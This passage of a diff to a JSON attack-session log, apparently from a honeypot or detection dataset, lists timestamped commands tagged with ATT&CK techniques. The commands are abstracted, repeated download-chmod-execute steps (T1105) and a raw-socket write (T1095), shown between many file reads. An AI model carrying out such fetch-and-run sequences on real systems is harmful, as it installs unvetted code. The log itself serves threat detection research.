+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:19:55Z"
         },
         {
           "seq": 28,
           "command": "cat <path>",
-          "since_prev_ms": 1493,
-          "at": "2026-12-18T00:02:37Z"
+          "since_prev_ms": 1001,
+          "at": "2026-12-17T05:19:56Z"
         },
         {
           "seq": 29,
           "command": "cat <path>",
-          "since_prev_ms": 1489,
-          "at": "2026-12-18T00:02:39Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:19:57Z"
         },
         {
           "seq": 30,
           "command": "cat <path>",
-          "since_prev_ms": 1503,
-          "at": "2026-12-18T00:02:40Z"
+          "since_prev_ms": 1007,
+          "at": "2026-12-17T05:19:58Z"
         },
         {
           "seq": 31,
-          "command": "cat <path>",
-          "since_prev_ms": 1493,
-          "at": "2026-12-18T00:02:42Z"
+          "command": "<program> -s -m <number> -o <path> <url>",
+          "since_prev_ms": 433,
+          "at": "2026-12-17T05:19:58Z",
+          "technique_id": "T1105",
+          "technique": "Ingress Tool Transfer"
         },
         {
           "seq": 32,
-          "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:02:43Z"
+          "command": "chmod +x <path>",
+          "since_prev_ms": 225,
+          "at": "2026-12-17T05:19:59Z",
+          "technique_id": "T1059.004",
+          "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
           "seq": 33,
-          "command": "cat <path>",
-          "since_prev_ms": 1493,
-          "at": "2026-12-18T00:02:45Z"
+          "command": "<program>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:19:59Z"
         },
         {
           "seq": 34,
           "command": "cat <path>",
-          "since_prev_ms": 1498,
-          "at": "2026-12-18T00:02:46Z"
+          "since_prev_ms": 780,
+          "at": "2026-12-17T05:19:59Z"
         },
         {
           "seq": 35,
           "command": "cat <path>",
-          "since_prev_ms": 1486,
-          "at": "2026-12-18T00:02:48Z"
+          "since_prev_ms": 1060,
+          "at": "2026-12-17T05:20:00Z"
         },
         {
           "seq": 36,
           "command": "cat <path>",
-          "since_prev_ms": 1567,
-          "at": "2026-12-18T00:02:49Z"
+          "since_prev_ms": 1011,
+          "at": "2026-12-17T05:20:01Z"
         },
         {
           "seq": 37,
           "command": "cat <path>",
-          "since_prev_ms": 1490,
-          "at": "2026-12-18T00:02:51Z"
+          "since_prev_ms": 1064,
+          "at": "2026-12-17T05:20:03Z"
         },
         {
           "seq": 38,
           "command": "cat <path>",
-          "since_prev_ms": 1514,
-          "at": "2026-12-18T00:02:52Z"
+          "since_prev_ms": 1512,
+          "at": "2026-12-17T05:20:04Z"
         },
         {
           "seq": 39,
           "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:02:54Z"
+          "since_prev_ms": 1007,
+          "at": "2026-12-17T05:20:05Z"
         },
         {
           "seq": 40,
           "command": "cat <path>",
-          "since_prev_ms": 2159,
-          "at": "2026-12-18T00:02:56Z"
+          "since_prev_ms": 993,
+          "at": "2026-12-17T05:20:06Z"
         },
         {
           "seq": 41,
           "command": "cat <path>",
-          "since_prev_ms": 1505,
-          "at": "2026-12-18T00:02:57Z"
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:20:07Z"
         },
         {
           "seq": 42,
           "command": "cat <path>",
-          "since_prev_ms": 1503,
-          "at": "2026-12-18T00:02:59Z"
+          "since_prev_ms": 1015,
+          "at": "2026-12-17T05:20:08Z"
         },
         {
           "seq": 43,
           "command": "cat <path>",
-          "since_prev_ms": 1502,
-          "at": "2026-12-18T00:03:00Z"
+          "since_prev_ms": 992,
+          "at": "2026-12-17T05:20:09Z"
         },
         {
           "seq": 44,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:03:02Z"
+          "since_prev_ms": 1007,
+          "at": "2026-12-17T05:20:10Z"
         },
         {
           "seq": 45,
           "command": "cat <path>",
-          "since_prev_ms": 1485,
-          "at": "2026-12-18T00:03:03Z"
+          "since_prev_ms": 1002,
+          "at": "2026-12-17T05:20:11Z"
         },
         {
           "seq": 46,
-          "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:03:05Z"
+          "command": "<program> -q -T <number> -O <path> <url>",
+          "since_prev_ms": 479,
+          "at": "2026-12-17T05:20:12Z",
+          "technique_id": "T1105",
+          "technique": "Ingress Tool Transfer"
         },
         {
           "seq": 47,
-          "command": "cat <path>",
-          "since_prev_ms": 1489,
-          "at": "2026-12-18T00:03:06Z"
+          "command": "chmod +x <path>",
+          "since_prev_ms": 226,
+          "at": "2026-12-17T05:20:12Z",
+          "technique_id": "T1059.004",
+          "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
           "seq": 48,
-          "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:03:08Z"
+          "command": "<program>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:20:12Z"
         },
         {
           "seq": 49,
           "command": "cat <path>",
-          "since_prev_ms": 1934,
-          "at": "2026-12-18T00:03:10Z"
+          "since_prev_ms": 770,
+          "at": "2026-12-17T05:20:13Z"
         },
         {
           "seq": 50,
           "command": "cat <path>",
-          "since_prev_ms": 1492,
-          "at": "2026-12-18T00:03:11Z"
+          "since_prev_ms": 1001,
+          "at": "2026-12-17T05:20:14Z"
         },
         {
           "seq": 51,
           "command": "cat <path>",
-          "since_prev_ms": 1528,
-          "at": "2026-12-18T00:03:13Z"
+          "since_prev_ms": 1092,
+          "at": "2026-12-17T05:20:15Z"
         },
         {
           "seq": 52,
           "command": "cat <path>",
-          "since_prev_ms": 1489,
-          "at": "2026-12-18T00:03:14Z"
+          "since_prev_ms": 915,
+          "at": "2026-12-17T05:20:16Z"
         },
         {
           "seq": 53,
           "command": "cat <path>",
-          "since_prev_ms": 1710,
-          "at": "2026-12-18T00:03:16Z"
+          "since_prev_ms": 995,
+          "at": "2026-12-17T05:20:17Z"
         },
         {
           "seq": 54,
           "command": "cat <path>",
-          "since_prev_ms": 1501,
-          "at": "2026-12-18T00:03:18Z"
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:20:18Z"
         },
         {
           "seq": 55,
           "command": "cat <path>",
-          "since_prev_ms": 1491,
-          "at": "2026-12-18T00:03:19Z"
+          "since_prev_ms": 1006,
+          "at": "2026-12-17T05:20:19Z"
         },
         {
           "seq": 56,
-          "command": "<program> -g -r <file> -l <path> <ip>",
-          "since_prev_ms": 3439,
-          "at": "2026-12-18T00:03:22Z",
-          "technique_id": "T1105",
-          "technique": "Ingress Tool Transfer"
+          "command": "cat <path>",
+          "since_prev_ms": 1009,
+          "at": "2026-12-17T05:20:20Z"
         },
         {
           "seq": 57,
-          "command": "chmod +x <path>",
-          "since_prev_ms": 222,
-          "at": "2026-12-18T00:03:23Z",
-          "technique_id": "T1059.004",
-          "technique": "Command and Scripting Interpreter: Unix Shell"
+          "command": "cat <path>",
+          "since_prev_ms": 1035,
+          "at": "2026-12-17T05:20:21Z"
         },
         {
           "seq": 58,
-          "command": "<program>",
-          "since_prev_ms": 0,
-          "at": "2026-12-18T00:03:23Z"
+          "command": "cat <path>",
+          "since_prev_ms": 961,
+          "at": "2026-12-17T05:20:22Z"
         },
         {
           "seq": 59,
           "command": "cat <path>",
-          "since_prev_ms": 827,
-          "at": "2026-12-18T00:03:24Z"
+          "since_prev_ms": 1001,
+          "at": "2026-12-17T05:20:23Z"
         },
         {
           "seq": 60,
           "command": "cat <path>",
-          "since_prev_ms": 1554,
-          "at": "2026-12-18T00:03:25Z"
+          "since_prev_ms": 1001,
+          "at": "2026-12-17T05:20:24Z"
         },
         {
           "seq": 61,
-          "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:03:27Z"
+          "command": "<program> <text> -q -T <number> -O <path> <url>",
+          "since_prev_ms": 451,
+          "at": "2026-12-17T05:20:24Z",
+          "technique_id": "T1105",
+          "technique": "Ingress Tool Transfer"
         },
         {
           "seq": 62,
-          "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:03:28Z"
+          "command": "chmod +x <path>",
+          "since_prev_ms": 221,
+          "at": "2026-12-17T05:20:24Z",
+          "technique_id": "T1059.004",
+          "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
           "seq": 63,
-          "command": "cat <path>",
-          "since_prev_ms": 1488,
-          "at": "2026-12-18T00:03:30Z"
+          "command": "<program>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:20:24Z"
         },
         {
           "seq": 64,
           "command": "cat <path>",
-          "since_prev_ms": 1495,
-          "at": "2026-12-18T00:03:31Z"
+          "since_prev_ms": 775,
+          "at": "2026-12-17T05:20:25Z"
         },
         {
           "seq": 65,
           "command": "cat <path>",
-          "since_prev_ms": 1705,
-          "at": "2026-12-18T00:03:33Z"
+          "since_prev_ms": 1000,
+          "at": "2026-12-17T05:20:26Z"
         },
         {
           "seq": 66,
           "command": "cat <path>",
-          "since_prev_ms": 1506,
-          "at": "2026-12-18T00:03:34Z"
+          "since_prev_ms": 1003,
+          "at": "2026-12-17T05:20:27Z"
         },
         {
           "seq": 67,
           "command": "cat <path>",
-          "since_prev_ms": 1501,
-          "at": "2026-12-18T00:03:36Z"
+          "since_prev_ms": 1013,
+          "at": "2026-12-17T05:20:28Z"
         },
         {
           "seq": 68,
           "command": "cat <path>",
-          "since_prev_ms": 1508,
-          "at": "2026-12-18T00:03:37Z"
+          "since_prev_ms": 1037,
+          "at": "2026-12-17T05:20:29Z"
         },
         {
           "seq": 69,
           "command": "cat <path>",
-          "since_prev_ms": 1524,
-          "at": "2026-12-18T00:03:39Z"
+          "since_prev_ms": 1014,
+          "at": "2026-12-17T05:20:30Z"
         },
         {
           "seq": 70,
           "command": "cat <path>",
-          "since_prev_ms": 1785,
-          "at": "2026-12-18T00:03:41Z"
+          "since_prev_ms": 948,
+          "at": "2026-12-17T05:20:31Z"
         },
         {
           "seq": 71,
           "command": "cat <path>",
-          "since_prev_ms": 1498,
-          "at": "2026-12-18T00:03:42Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:20:32Z"
         },
         {
           "seq": 72,
           "command": "cat <path>",
-          "since_prev_ms": 2102,
-          "at": "2026-12-18T00:03:44Z"
+          "since_prev_ms": 1018,
+          "at": "2026-12-17T05:20:33Z"
         },
         {
           "seq": 73,
           "command": "cat <path>",
-          "since_prev_ms": 1489,
-          "at": "2026-12-18T00:03:46Z"
+          "since_prev_ms": 984,
+          "at": "2026-12-17T05:20:34Z"
         },
         {
           "seq": 74,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:03:47Z"
+          "since_prev_ms": 1006,
+          "at": "2026-12-17T05:20:35Z"
         },
         {
           "seq": 75,
           "command": "cat <path>",
-          "since_prev_ms": 1484,
-          "at": "2026-12-18T00:03:49Z"
+          "since_prev_ms": 1003,
+          "at": "2026-12-17T05:20:36Z"
         },
         {
           "seq": 76,
-          "command": "cat <path>",
-          "since_prev_ms": 1491,
-          "at": "2026-12-18T00:03:50Z"
+          "command": "<program> -q -T <number> -O <path> <url>",
+          "since_prev_ms": 1129,
+          "at": "2026-12-17T05:20:37Z",
+          "technique_id": "T1105",
+          "technique": "Ingress Tool Transfer"
         },
         {
           "seq": 77,
-          "command": "cat <path>",
-          "since_prev_ms": 1498,
-          "at": "2026-12-18T00:03:52Z"
+          "command": "chmod +x <path>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:20:37Z",
+          "technique_id": "T1059.004",
+          "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
           "seq": 78,
-          "command": "cat <path>",
-          "since_prev_ms": 2003,
-          "at": "2026-12-18T00:03:54Z"
+          "command": "<program>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:20:37Z"
         },
         {
           "seq": 79,
           "command": "cat <path>",
-          "since_prev_ms": 2176,
-          "at": "2026-12-18T00:03:56Z"
+          "since_prev_ms": 327,
+          "at": "2026-12-17T05:20:37Z"
         },
         {
           "seq": 80,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:03:57Z"
+          "since_prev_ms": 1197,
+          "at": "2026-12-17T05:20:39Z"
         },
         {
           "seq": 81,
           "command": "cat <path>",
-          "since_prev_ms": 1495,
-          "at": "2026-12-18T00:03:59Z"
+          "since_prev_ms": 1017,
+          "at": "2026-12-17T05:20:40Z"
         },
         {
           "seq": 82,
           "command": "cat <path>",
-          "since_prev_ms": 2188,
-          "at": "2026-12-18T00:04:01Z"
+          "since_prev_ms": 1005,
+          "at": "2026-12-17T05:20:41Z"
         },
         {
           "seq": 83,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:04:03Z"
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:20:42Z"
         },
         {
           "seq": 84,
           "command": "cat <path>",
-          "since_prev_ms": 1496,
-          "at": "2026-12-18T00:04:04Z"
+          "since_prev_ms": 1012,
+          "at": "2026-12-17T05:20:43Z"
         },
         {
           "seq": 85,
           "command": "cat <path>",
-          "since_prev_ms": 1491,
-          "at": "2026-12-18T00:04:06Z"
+          "since_prev_ms": 998,
+          "at": "2026-12-17T05:20:44Z"
         },
         {
           "seq": 86,
           "command": "cat <path>",
-          "since_prev_ms": 1495,
-          "at": "2026-12-18T00:04:07Z"
+          "since_prev_ms": 1005,
+          "at": "2026-12-17T05:20:45Z"
         },
         {
           "seq": 87,
           "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:04:09Z"
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:20:46Z"
         },
         {
           "seq": 88,
           "command": "cat <path>",
-          "since_prev_ms": 2067,
-          "at": "2026-12-18T00:04:11Z"
+          "since_prev_ms": 1003,
+          "at": "2026-12-17T05:20:47Z"
         },
         {
           "seq": 89,
           "command": "cat <path>",
-          "since_prev_ms": 1924,
-          "at": "2026-12-18T00:04:13Z"
+          "since_prev_ms": 997,
+          "at": "2026-12-17T05:20:48Z"
         },
         {
           "seq": 90,
           "command": "cat <path>",
-          "since_prev_ms": 2164,
-          "at": "2026-12-18T00:04:15Z"
+          "since_prev_ms": 1010,
+          "at": "2026-12-17T05:20:49Z"
         },
         {
           "seq": 91,
-          "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:04:16Z"
+          "command": "<program> <text> -g -r <file> -l <path> <ip>",
+          "since_prev_ms": 453,
+          "at": "2026-12-17T05:20:49Z",
+          "technique_id": "T1105",
+          "technique": "Ingress Tool Transfer"
         },
         {
           "seq": 92,
-          "command": "cat <path>",
-          "since_prev_ms": 1504,
-          "at": "2026-12-18T00:04:18Z"
+          "command": "chmod +x <path>",
+          "since_prev_ms": 235,
+          "at": "2026-12-17T05:20:49Z",
+          "technique_id": "T1059.004",
+          "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
           "seq": 93,
-          "command": "cat <path>",
-          "since_prev_ms": 2210,
-          "at": "2026-12-18T00:04:20Z"
+          "command": "<program>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:20:49Z"
         },
         {
           "seq": 94,
           "command": "cat <path>",
-          "since_prev_ms": 1486,
-          "at": "2026-12-18T00:04:21Z"
+          "since_prev_ms": 809,
+          "at": "2026-12-17T05:20:50Z"
         },
         {
           "seq": 95,
           "command": "cat <path>",
-          "since_prev_ms": 1492,
-          "at": "2026-12-18T00:04:23Z"
+          "since_prev_ms": 964,
+          "at": "2026-12-17T05:20:51Z"
         },
         {
           "seq": 96,
-          "command": "<program> <text> -q -T <number> -O <path> <url>",
-          "since_prev_ms": 3471,
-          "at": "2026-12-18T00:04:26Z",
-          "technique_id": "T1105",
-          "technique": "Ingress Tool Transfer"
+          "command": "cat <path>",
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:20:52Z"
         },
         {
           "seq": 97,
-          "command": "chmod +x <path>",
-          "since_prev_ms": 222,
-          "at": "2026-12-18T00:04:27Z",
-          "technique_id": "T1059.004",
-          "technique": "Command and Scripting Interpreter: Unix Shell"
+          "command": "cat <path>",
+          "since_prev_ms": 1014,
+          "at": "2026-12-17T05:20:53Z"
         },
         {
           "seq": 98,
-          "command": "<program>",
-          "since_prev_ms": 0,
-          "at": "2026-12-18T00:04:27Z"
+          "command": "cat <path>",
+          "since_prev_ms": 986,
+          "at": "2026-12-17T05:20:54Z"
         },
         {
           "seq": 99,
           "command": "cat <path>",
-          "since_prev_ms": 833,
-          "at": "2026-12-18T00:04:27Z"
+          "since_prev_ms": 996,
+          "at": "2026-12-17T05:20:55Z"
         },
         {
           "seq": 100,
           "command": "cat <path>",
-          "since_prev_ms": 1492,
-          "at": "2026-12-18T00:04:29Z"
+          "since_prev_ms": 1001,
+          "at": "2026-12-17T05:20:56Z"
         },
         {
           "seq": 101,
           "command": "cat <path>",
-          "since_prev_ms": 1500,
-          "at": "2026-12-18T00:04:30Z"
+          "since_prev_ms": 997,
+          "at": "2026-12-17T05:20:57Z"
         },
         {
           "seq": 102,
           "command": "cat <path>",
-          "since_prev_ms": 1480,
-          "at": "2026-12-18T00:04:32Z"
+          "since_prev_ms": 1907,
+          "at": "2026-12-17T05:20:59Z"
         },
         {
           "seq": 103,
           "command": "cat <path>",
-          "since_prev_ms": 1485,
-          "at": "2026-12-18T00:04:33Z"
+          "since_prev_ms": 226,
+          "at": "2026-12-17T05:20:59Z"
         },
         {
           "seq": 104,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:04:35Z"
+          "since_prev_ms": 1242,
+          "at": "2026-12-17T05:21:01Z"
         },
         {
           "seq": 105,
           "command": "cat <path>",
-          "since_prev_ms": 1840,
-          "at": "2026-12-18T00:04:37Z"
+          "since_prev_ms": 1008,
+          "at": "2026-12-17T05:21:02Z"
         },
         {
           "seq": 106,
           "command": "cat <path>",
-          "since_prev_ms": 1517,
-          "at": "2026-12-18T00:04:38Z"
+          "since_prev_ms": 1011,
+          "at": "2026-12-17T05:21:03Z"
         },
         {
           "seq": 107,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:04:40Z"
+          "since_prev_ms": 986,
+          "at": "2026-12-17T05:21:04Z"
         },
         {
           "seq": 108,
           "command": "cat <path>",
-          "since_prev_ms": 1508,
-          "at": "2026-12-18T00:04:41Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:21:05Z"
         },
         {
           "seq": 109,
           "command": "cat <path>",
-          "since_prev_ms": 1500,
-          "at": "2026-12-18T00:04:43Z"
+          "since_prev_ms": 996,
+          "at": "2026-12-17T05:21:06Z"
         },
         {
           "seq": 110,
           "command": "cat <path>",
-          "since_prev_ms": 1508,
-          "at": "2026-12-18T00:04:44Z"
+          "since_prev_ms": 1005,
+          "at": "2026-12-17T05:21:07Z"
         },
         {
           "seq": 111,
           "command": "cat <path>",
-          "since_prev_ms": 1498,
-          "at": "2026-12-18T00:04:46Z"
+          "since_prev_ms": 998,
+          "at": "2026-12-17T05:21:08Z"
         },
         {
           "seq": 112,
           "command": "cat <path>",
-          "since_prev_ms": 1544,
-          "at": "2026-12-18T00:04:47Z"
+          "since_prev_ms": 1000,
+          "at": "2026-12-17T05:21:09Z"
         },
         {
           "seq": 113,
           "command": "cat <path>",
-          "since_prev_ms": 1497,
-          "at": "2026-12-18T00:04:49Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:21:10Z"
         },
         {
           "seq": 114,
           "command": "cat <path>",
-          "since_prev_ms": 1522,
-          "at": "2026-12-18T00:04:50Z"
+          "since_prev_ms": 1002,
+          "at": "2026-12-17T05:21:11Z"
         },
         {
           "seq": 115,
           "command": "cat <path>",
-          "since_prev_ms": 1485,
-          "at": "2026-12-18T00:04:52Z"
+          "since_prev_ms": 996,
+          "at": "2026-12-17T05:21:12Z"
         },
         {
           "seq": 116,
           "command": "cat <path>",
-          "since_prev_ms": 1492,
-          "at": "2026-12-18T00:04:53Z"
+          "since_prev_ms": 1000,
+          "at": "2026-12-17T05:21:13Z"
         },
         {
           "seq": 117,
           "command": "cat <path>",
-          "since_prev_ms": 1487,
-          "at": "2026-12-18T00:04:55Z"
+          "since_prev_ms": 1012,
+          "at": "2026-12-17T05:21:14Z"
         },
         {
           "seq": 118,
           "command": "cat <path>",
-          "since_prev_ms": 1524,
-          "at": "2026-12-18T00:04:56Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:21:15Z"
         },
         {
           "seq": 119,
-          "command": "cat <path>",
-          "since_prev_ms": 1504,
-          "at": "2026-12-18T00:04:58Z"
+          "command": "<program> -g -r <file> -l <path> <ip>",
+          "since_prev_ms": 1125,
+          "at": "2026-12-17T05:21:16Z",
+          "technique_id": "T1105",
+          "technique": "Ingress Tool Transfer"
         },
         {
           "seq": 120,
-          "command": "cat <path>",
-          "since_prev_ms": 1501,
-          "at": "2026-12-18T00:04:59Z"
+          "command": "chmod +x <path>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:21:16Z",
+          "technique_id": "T1059.004",
+          "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
           "seq": 121,
-          "command": "cat <path>",
-          "since_prev_ms": 1507,
-          "at": "2026-12-18T00:05:01Z"
+          "command": "<program>",
+          "since_prev_ms": 0,
+          "at": "2026-12-17T05:21:16Z"
         },
         {
           "seq": 122,
           "command": "cat <path>",
-          "since_prev_ms": 1486,
-          "at": "2026-12-18T00:05:02Z"
+          "since_prev_ms": 315,
+          "at": "2026-12-17T05:21:16Z"
         },
         {
           "seq": 123,
           "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:05:04Z"
+          "since_prev_ms": 1137,
+          "at": "2026-12-17T05:21:17Z"
         },
         {
           "seq": 124,
           "command": "cat <path>",
-          "since_prev_ms": 1516,
-          "at": "2026-12-18T00:05:05Z"
+          "since_prev_ms": 1010,
+          "at": "2026-12-17T05:21:18Z"
         },
         {
           "seq": 125,
           "command": "cat <path>",
-          "since_prev_ms": 1713,
-          "at": "2026-12-18T00:05:07Z"
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:21:19Z"
         },
         {
           "seq": 126,
           "command": "cat <path>",
-          "since_prev_ms": 1506,
-          "at": "2026-12-18T00:05:09Z"
+          "since_prev_ms": 1002,
+          "at": "2026-12-17T05:21:20Z"
         },
         {
           "seq": 127,
           "command": "cat <path>",
-          "since_prev_ms": 1987,
-          "at": "2026-12-18T00:05:10Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:21:21Z"
         },
         {
           "seq": 128,
           "command": "cat <path>",
-          "since_prev_ms": 1496,
-          "at": "2026-12-18T00:05:12Z"
+          "since_prev_ms": 995,
+          "at": "2026-12-17T05:21:22Z"
         },
         {
           "seq": 129,
-          "command": "<program> -s -m <number> -o <path> <url>",
-          "since_prev_ms": 3448,
-          "at": "2026-12-18T00:05:15Z",
-          "technique_id": "T1105",
-          "technique": "Ingress Tool Transfer"
+          "command": "cat <path>",
+          "since_prev_ms": 1017,
+          "at": "2026-12-17T05:21:23Z"
         },
         {
           "seq": 130,
-          "command": "chmod +x <path>",
-          "since_prev_ms": 219,
-          "at": "2026-12-18T00:05:16Z",
-          "technique_id": "T1059.004",
-          "technique": "Command and Scripting Interpreter: Unix Shell"
+          "command": "cat <path>",
+          "since_prev_ms": 989,
+          "at": "2026-12-17T05:21:24Z"
         },
         {
           "seq": 131,
-          "command": "<program>",
-          "since_prev_ms": 0,
-          "at": "2026-12-18T00:05:16Z"
+          "command": "cat <path>",
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:21:25Z"
         },
         {
           "seq": 132,
           "command": "cat <path>",
-          "since_prev_ms": 836,
-          "at": "2026-12-18T00:05:16Z"
+          "since_prev_ms": 1014,
+          "at": "2026-12-17T05:21:26Z"
         },
         {
           "seq": 133,
           "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:05:18Z"
+          "since_prev_ms": 1001,
+          "at": "2026-12-17T05:21:27Z"
         },
         {
           "seq": 134,
           "command": "cat <path>",
-          "since_prev_ms": 2028,
-          "at": "2026-12-18T00:05:20Z"
+          "since_prev_ms": 1000,
+          "at": "2026-12-17T05:21:28Z"
         },
         {
           "seq": 135,
           "command": "cat <path>",
-          "since_prev_ms": 2249,
-          "at": "2026-12-18T00:05:22Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:21:29Z"
         },
         {
           "seq": 136,
           "command": "cat <path>",
-          "since_prev_ms": 1533,
-          "at": "2026-12-18T00:05:24Z"
+          "since_prev_ms": 1004,
+          "at": "2026-12-17T05:21:30Z"
         },
         {
           "seq": 137,
           "command": "cat <path>",
-          "since_prev_ms": 1926,
-          "at": "2026-12-18T00:05:26Z"
+          "since_prev_ms": 998,
+          "at": "2026-12-17T05:21:31Z"
         },
         {
           "seq": 138,
           "command": "cat <path>",
-          "since_prev_ms": 1511,
-          "at": "2026-12-18T00:05:27Z"
+          "since_prev_ms": 1019,
+          "at": "2026-12-17T05:21:32Z"
         },
         {
           "seq": 139,
           "command": "cat <path>",
-          "since_prev_ms": 1501,
-          "at": "2026-12-18T00:05:29Z"
+          "since_prev_ms": 989,
+          "at": "2026-12-17T05:21:33Z"
         },
         {
           "seq": 140,
           "command": "cat <path>",
-          "since_prev_ms": 1501,
-          "at": "2026-12-18T00:05:30Z"
+          "since_prev_ms": 999,
+          "at": "2026-12-17T05:21:34Z"
         },
         {
           "seq": 141,
           "command": "cat <path>",
-          "since_prev_ms": 1516,
-          "at": "2026-12-18T00:05:32Z"
+          "since_prev_ms": 1513,
+          "at": "2026-12-17T05:21:36Z"
         },
         {
           "seq": 142,
           "command": "cat <path>",
-          "since_prev_ms": 1498,
-          "at": "2026-12-18T00:05:33Z"
+          "since_prev_ms": 534,
+          "at": "2026-12-17T05:21:36Z"
         },
         {
           "seq": 143,
           "command": "cat <path>",
-          "since_prev_ms": 1510,
-          "at": "2026-12-18T00:05:35Z"
+          "since_prev_ms": 1450,
+          "at": "2026-12-17T05:21:38Z"
         },
         {
           "seq": 144,
           "command": "cat <path>",
-          "since_prev_ms": 1499,
-          "at": "2026-12-18T00:05:36Z"
+          "since_prev_ms": 548,
+          "at": "2026-12-17T05:21:38Z"
         },
         {
           "seq": 145,
           "command": "cat <path>",
-          "since_prev_ms": 1493,
-          "at": "2026-12-18T00:05:38Z"
+          "since_prev_ms": 1000,
+          "at": "2026-12-17T05:21:39Z"
         },
         {
           "seq": 146,
           "command": "cat <path>",
-          "since_prev_ms": 1509,
-          "at": "2026-12-18T00:05:39Z"
+          "since_prev_ms": 1002,
+          "at": "2026-12-17T05:21:40Z"
         },
         {
           "seq": 147,
-          "command": "cat <path>",
-          "since_prev_ms": 1516,
-          "at": "2026-12-18T00:05:41Z"
+          "command": "<program> <text> <ip> <number> > <path>",
+          "since_prev_ms": 448,
+          "at": "2026-12-17T05:21:41Z",
+          "technique_id": "T1095",
+          "technique": "Non-Application Layer Protocol"
         },
         {
           "seq": 148,
-          "command": "cat <path>",
-          "since_prev_ms": 1491,
-          "at": "2026-12-18T00:05:42Z"
-        },
-        {
-          "seq": 149,
-          "command": "cat <path>",
-          "since_prev_ms": 1494,
-          "at": "2026-12-18T00:05:44Z"
-        },
-        {
-          "seq": 150,
-          "command": "cat <path>",
-          "since_prev_ms": 1503,
-          "at": "2026-12-18T00:05:45Z"
-        },
-        {
-          "seq": 151,
-          "command": "cat <path>",
-          "since_prev_ms": 1536,
-          "at": "2026-12-18T00:05:47Z"
-        },
-        {
-          "seq": 152,
-          "command": "cat <path>",
-          "since_prev_ms": 1511,
-          "at": "2026-12-18T00:05:48Z"
-        },
-        {
-          "seq": 153,
-          "command": "cat <path>",
-          "since_prev_ms": 1694,
-          "at": "2026-12-18T00:05:50Z"
-        },
-        {
-          "seq": 154,
-          "command": "cat <path>",
-          "since_prev_ms": 1481,
-          "at": "2026-12-18T00:05:51Z"
-        },
-        {
-          "seq": 155,
-          "command": "cat <path>",
-          "since_prev_ms": 1487,
-          "at": "2026-12-18T00:05:53Z"
-        },
-        {
-          "seq": 156,
-          "command": "cat <path>",
-          "since_prev_ms": 1983,
-          "at": "2026-12-18T00:05:55Z"
-        },
-        {
-          "seq": 157,
-          "command": "cat <path>",
-          "since_prev_ms": 1535,
-          "at": "2026-12-18T00:05:56Z"
-        },
-        {
-          "seq": 158,
-          "command": "cat <path>",
-          "since_prev_ms": 1500,
-          "at": "2026-12-18T00:05:58Z"
-        },
-        {
-          "seq": 159,
-          "command": "cat <path>",
-          "since_prev_ms": 1487,
-          "at": "2026-12-18T00:05:59Z"
-        },
-        {
-          "seq": 160,
-          "command": "cat <path>",
-          "since_prev_ms": 1493,
-          "at": "2026-12-18T00:06:01Z"
-        },
-        {
-          "seq": 161,
-          "command": "<program> -q -T <number> -O <path> <url>",
-          "since_prev_ms": 3436,
-          "at": "2026-12-18T00:06:04Z",
-          "technique_id": "T1105",
-          "technique": "Ingress Tool Transfer"
-        },
-        {
-          "seq": 162,
           "command": "chmod +x <path>",
-          "since_prev_ms": 231,
-          "at": "2026-12-18T00:06:05Z",
+          "since_prev_ms": 225,
+          "at": "2026-12-17T05:21:41Z",
           "technique_id": "T1059.004",
           "technique": "Command and Scripting Interpreter: Unix Shell"
         },
         {
-          "seq": 163,
+          "seq": 149,
           "command": "<program>",
           "since_prev_ms": 0,
-          "at": "2026-12-18T00:06:05Z"
+          "at": "2026-12-17T05:21:41Z"
+        },
+        {
+          "seq": 150,
+          "command": "cat <path>",
+          "since_prev_ms": 801,
+          "at": "2026-12-17T05:21:42Z"
+        },
+        {
+          "seq": 151,
+          "command": "cat <path>",
+          "since_prev_ms": 986,
